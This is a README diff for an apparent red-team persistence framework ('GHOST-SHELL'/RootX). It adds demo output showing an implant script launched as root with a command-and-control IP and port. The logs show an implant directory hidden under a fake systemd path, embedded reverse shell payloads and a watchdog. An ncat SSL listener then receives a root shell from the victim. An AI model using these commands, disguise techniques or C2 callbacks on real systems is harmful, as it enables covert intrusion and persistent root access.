@@ -78,9 +78,47 @@ chmod +x worm-4.sh
 
 > **Note:** Screenshots, detection logs from Wazuh/auditd, and execution recordings are documented in [`docs/`](docs/) and [`poc/`](poc/).
 
-<!-- User Demo Placement Zone -->
+![RootX Live Demonstration](docs/demo.gif)
+
+### 📊 Demonstration Artifacts
+- **High-Resolution Terminal Capture:** [`docs/preview.png`](docs/preview.png)
+- **High-Definition Demo Video:** [`docs/demo.mp4`](docs/demo.mp4)
+
+*1. Victim Endpoint — Implant Deployment & Persistence Hooking:*
+```text
+$ sudo ./kraken3.sh --c2-ip 10.96.88.135 --c2-port 13002
+
+╔══════════════════════════════════════════════════╗
+║  GHOST-SHELL v4.0  -  BOOT-SAFE EDITION          ║
+║  Red Team Persistence Framework                  ║
+║  For authorized use in controlled environments   ║
+╚══════════════════════════════════════════════════╝
+
+[2026-09-16 06:54:47] [DEBUG]   Running as root.
+[2026-09-16 06:54:47] [INFO]    Checking dependencies ...
+[2026-09-16 06:54:47] [SUCCESS] Dependency check complete.
+[2026-09-16 06:54:47] [INFO]    C2 Endpoints: [0] 10.96.88.135:13002
+[2026-09-16 06:54:47] [INFO]    Stealth Mode : high | Initial Delay: 30s
+[2026-09-16 06:54:47] [INFO]    Creating implant directory structure ...
+[2026-09-16 06:54:47] [SUCCESS] Directory structure: /usr/lib/systemd/.systemd-resolved-updater
+[2026-09-16 06:54:47] [INFO]    Generating encrypted configuration ...
+[2026-09-16 06:54:47] [SUCCESS] Reverse shell payloads generated & embedded.
+[2026-09-16 06:54:47] [INFO]    Creating regeneration script & watchdog ...
 ```
-[ Drop your demo.gif or demo.mp4 recording here: docs/demo.gif ]
+
+*2. Red Team C2 Gateway — Encrypted SSL Callback & Root Escalation:*
+```text
+nick@nick ~ % ncat -lnvp 13002 --ssl
+Ncat: Version 7.99 ( https://nmap.org/ncat )
+Ncat: Listening on 0.0.0.0:13002
+Ncat: Connection from 10.96.88.204:34280.
+bash: cannot set terminal process group (19435): Inappropriate ioctl for device
+bash: no job control in this shell
+root@kali:/# whoami
+root
+root@kali:/# id
+uid=0(root) gid=0(root) groups=0(root)
+root@kali:/# 
 ```
 
 ---
